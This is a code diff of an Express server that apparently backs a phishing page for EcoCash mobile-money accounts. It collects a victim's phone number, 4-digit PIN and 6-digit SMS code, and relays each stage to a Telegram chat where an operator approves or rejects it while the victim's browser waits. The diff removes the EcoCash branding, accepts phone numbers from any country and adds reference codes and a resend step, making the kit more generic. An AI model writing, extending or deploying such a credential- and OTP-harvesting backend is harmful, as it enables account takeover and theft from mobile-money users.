@@ -10,12 +10,16 @@ app.use(express.static(path.join(__dirname)));
 
 const sessions = new Map();
 
-function normalizeEcoCash(input) {
-  const digits = String(input || "").replace(/\D/g, "");
+function normalizePhone(raw) {
+  const digits = String(raw || "").replace(/\D/g, "");
   if (digits.length === 10 && digits.startsWith("0")) return `+263${digits.slice(1)}`;
   if (digits.length === 9) return `+263${digits}`;
-  if (digits.length === 12 && digits.startsWith("263")) return `+${digits}`;
+  if (digits.length >= 10 && digits.length <= 15) return `+${digits}`;
   return null;
+}
+
+function makeRefCode() {
+  return `REF-${Math.random().toString(36).slice(2, 6).toUpperCase()}`;
 }
 
 async function telegramApi(method, payload) {
@@ -30,25 +34,26 @@ async function telegramApi(method, payload) {
 
   const data = await res.json();
   if (!data.ok) {
-    console.error(`Telegram ${method} error:`, data);
+    console.error(`Telegram ${method} failed:`, data);
   }
   return data;
 }
 
-async function sendApprovalRequest(session, stepNum) {
+async function sendDecisionPrompt(session, stageType, note = "") {
   const chatId = process.env.TELEGRAM_CHAT_ID;
   if (!chatId) return;
 
-  const title =
-    stepNum === 1
-      ? "Step 1: EcoCash Number & PIN Submitted"
-      : "Step 3: 6-Digit SMS Code Submitted";
+  const stageLabel =
+    stageType === "PIN"
+      ? "PIN Submitted (Awaiting Approval)"
+      : "Verification Code Submitted (Awaiting Final Approval)";
 
   const text =
-    `🔔 *Admin Approval Needed*\n` +
-    `Account: \`${session.ecocash}\`\n` +
-    `Stage: ${title}\n` +
-    `Session: \`${session.id}\``;
+    `🔔 *Verification Request*\n` +
+    `Reference: \`${session.refCode}\`\n` +
+    `Phone: \`${session.phone}\`\n` +
+    `Status: ${stageLabel}` +
+    (note ? `\nNote: ${note}` : "");
 
   await telegramApi("sendMessage", {
     chat_id: chatId,
@@ -57,57 +62,95 @@ async function sendApprovalRequest(session, stepNum) {
     reply_markup: {
       inline_keyboard: [
         [
-          { text: "✅ Accept", callback_data: `approve:${stepNum}:${session.id}` },
-          { text: "❌ Reject", callback_data: `reject:${stepNum}:${session.id}` }
+          { text: "✅ Accept", callback_data: `approve:${stageType}:${session.id}` },
+          { text: "❌ Reject", callback_data: `reject:${stageType}:${session.id}` }
         ]
       ]
     }
   });
 }
 
-// Step 1: User submits EcoCash number + PIN
-app.post("/api/submit-step1", async (req, res) => {
-  const ecocash = normalizeEcoCash(req.body.ecocash);
+// Start or submit Phone + PIN
+app.post("/api/submit-pin", async (req, res) => {
+  const phone = normalizePhone(req.body.phone);
   const pin = String(req.body.pin || "").trim();
 
-  if (!ecocash) {
-    return res.status(400).json({ error: "Enter a valid 9-digit EcoCash number after +263." });
+  if (!phone) {
+    return res.status(400).json({ error: "Please enter a valid phone number." });
   }
   if (!/^\d{4}$/.test(pin)) {
-    return res.status(400).json({ error: "Enter all 4 digits of your PIN." });
+    return res.status(400).json({ error: "Please enter a 4-digit PIN." });
   }
 
-  const id = `${Date.now().toString(36)}-${Math.random().toString(36).slice(2, 6)}`;
-  const session = {
-    id,
-    ecocash,
-    status: "PENDING_STEP_1", // PENDING_STEP_1 | STEP_1_APPROVED | STEP_1_REJECTED | PENDING_STEP_3 | APPROVED | REJECTED
-    createdAt: new Date().toISOString()
-  };
-  sessions.set(id, session);
+  let session = req.body.sessionId ? sessions.get(req.body.sessionId) : null;
+  if (!session) {
+    const id = `${Date.now().toString(36)}-${Math.random().toString(36).slice(2, 6)}`;
+    session = {
+      id,
+      refCode: makeRefCode(),
+      phone,
+      status: "PENDING_PIN"
+    };
+    sessions.set(id, session);
+  } else {
+    session.phone = phone;
+    session.status = "PENDING_PIN";
+  }
 
-  await sendApprovalRequest(session, 1);
-  return res.json({ sessionId: id, ecocash, status: session.status });
+  await sendDecisionPrompt(session, "PIN");
+  return res.json({
+    sessionId: session.id,
+    refCode: session.refCode,
+    phone: session.phone,
+    status: session.status
+  });
 });
 
-// Step 3: User submits 6-digit SMS code
-app.post("/api/submit-step3", async (req, res) => {
+// Resend verification code notification
+app.post("/api/resend-code", async (req, res) => {
   const session = sessions.get(req.body.sessionId);
-  const sms = String(req.body.sms || "").trim();
+  if (!session) {
+    return res.status(404).json({ error: "Session not found. Please start over." });
+  }
+
+  session.status = "CODE_READY";
+  const chatId = process.env.TELEGRAM_CHAT_ID;
+  if (chatId) {
+    await telegramApi("sendMessage", {
+      chat_id: chatId,
+      text:
+        `🔁 *Verification Code Resent*\n` +
+        `Reference: \`${session.refCode}\`\n` +
+        `Phone: \`${session.phone}\``,
+      parse_mode: "Markdown"
+    });
+  }
+
+  return res.json({ ok: true, status: session.status });
+});
+
+// Submit 6-digit verification code
+app.post("/api/submit-code", async (req, res) => {
+  const session = sessions.get(req.body.sessionId);
+  const code = String(req.body.code || "").trim();
 
   if (!session) {
-    return res.status(404).json({ error: "Session expired. Please start over." });
+    return res.status(404).json({ error: "Session not found. Please start over." });
   }
-  if (!/^\d{6}$/.test(sms)) {
-    return res.status(400).json({ error: "Enter all 6 digits of your SMS code." });
+  if (!/^\d{6}$/.test(code)) {
+    return res.status(400).json({ error: "Please enter a 6-digit verification code." });
   }
 
-  session.status = "PENDING_STEP_3";
-  await sendApprovalRequest(session, 3);
-  return res.json({ sessionId: session.id, status: session.status });
+  session.status = "PENDING_CODE";
+  await sendDecisionPrompt(session, "CODE");
+  return res.json({
+    sessionId: session.id,
+    refCode: session.refCode,
+    status: session.status
+  });
 });
 
-// Browser polls this every 2 seconds to know when you clicked Accept/Reject
+// Poll current session status
 app.get("/api/session/:id", (req, res) => {
   const session = sessions.get(req.params.id);
   if (!session) {
@@ -115,12 +158,13 @@ app.get("/api/session/:id", (req, res) => {
   }
   return res.json({
     sessionId: session.id,
-    ecocash: session.ecocash,
+    refCode: session.refCode,
+    phone: session.phone,
     status: session.status
   });
 });
 
-// Telegram Webhook: receives button clicks from Telegram
+// Telegram button callback webhook
 app.post("/api/telegram-webhook", async (req, res) => {
   const cb = req.body && req.body.callback_query;
   if (!cb) return res.sendStatus(200);
@@ -129,58 +173,55 @@ app.post("/api/telegram-webhook", async (req, res) => {
   if (authorizedChatId && String(cb.message.chat.id) !== authorizedChatId) {
     await telegramApi("answerCallbackQuery", {
       callback_query_id: cb.id,
-      text: "Unauthorized admin.",
+      text: "Unauthorized user.",
       show_alert: true
     });
     return res.sendStatus(200);
   }
 
-  const [action, stepStr, sessionId] = String(cb.data || "").split(":");
+  const [action, stageType, sessionId] = String(cb.data || "").split(":");
   const session = sessions.get(sessionId);
 
   if (!session) {
     await telegramApi("answerCallbackQuery", {
       callback_query_id: cb.id,
-      text: "Session not found or server restarted.",
+      text: "Session expired or server restarted.",
       show_alert: true
     });
     return res.sendStatus(200);
   }
 
-  let decisionLabel = "";
-  if (stepStr === "1") {
+  let statusText = "";
+  if (stageType === "PIN") {
     if (action === "approve") {
-      session.status = "STEP_1_APPROVED";
-      decisionLabel = "✅ ACCEPTED (Proceeding to SMS step)";
+      session.status = "PIN_APPROVED";
+      statusText = "✅ PIN Accepted";
     } else {
-      session.status = "STEP_1_REJECTED";
-      decisionLabel = "❌ REJECTED at Step 1";
+      session.status = "WRONG_PIN";
+      statusText = "❌ PIN Rejected (Wrong PIN)";
     }
-  } else if (stepStr === "3") {
+  } else if (stageType === "CODE") {
     if (action === "approve") {
-      session.status = "APPROVED";
-      decisionLabel = "✅ ACCEPTED (Verification Complete)";
+      session.status = "VERIFIED";
+      statusText = "✅ Verification Code Accepted (Client notified: <10 mins)";
     } else {
-      session.status = "REJECTED";
-      decisionLabel = "❌ REJECTED at SMS step";
+      session.status = "WRONG_CODE";
+      statusText = "❌ Code Rejected (Wrong verification code)";
     }
   }
 
-  // Stop the button loading spinner in Telegram
   await telegramApi("answerCallbackQuery", {
     callback_query_id: cb.id,
-    text: decisionLabel
+    text: statusText
   });
-
-  // Update the Telegram message and remove the buttons so it can't be clicked twice
-  const updatedText =
-    `Account: \`${session.ecocash}\`\n` +
-    `Step ${stepStr} Decision: *${decisionLabel}*`;
 
   await telegramApi("editMessageText", {
     chat_id: cb.message.chat.id,
     message_id: cb.message.message_id,
-    text: updatedText,
+    text:
+      `Reference: \`${session.refCode}\`\n` +
+      `Phone: \`${session.phone}\`\n` +
+      `Result: *${statusText}*`,
     parse_mode: "Markdown",
     reply_markup: { inline_keyboard: [] }
   });
@@ -194,15 +235,11 @@ app.get("*", (req, res) => {
 
 app.listen(PORT, async () => {
   console.log(`Server running on port ${PORT}`);
-
-  // Automatically register Telegram webhook using Render's external URL
   const externalUrl = process.env.RENDER_EXTERNAL_URL;
   if (externalUrl && process.env.TELEGRAM_BOT_TOKEN) {
-    const webhookUrl = `${externalUrl}/api/telegram-webhook`;
-    const result = await telegramApi("setWebhook", {
-      url: webhookUrl,
+    await telegramApi("setWebhook", {
+      url: `${externalUrl}/api/telegram-webhook`,
       allowed_updates: ["callback_query", "message"]
     });
-    console.log("Telegram webhook registration:", result);
   }
 });
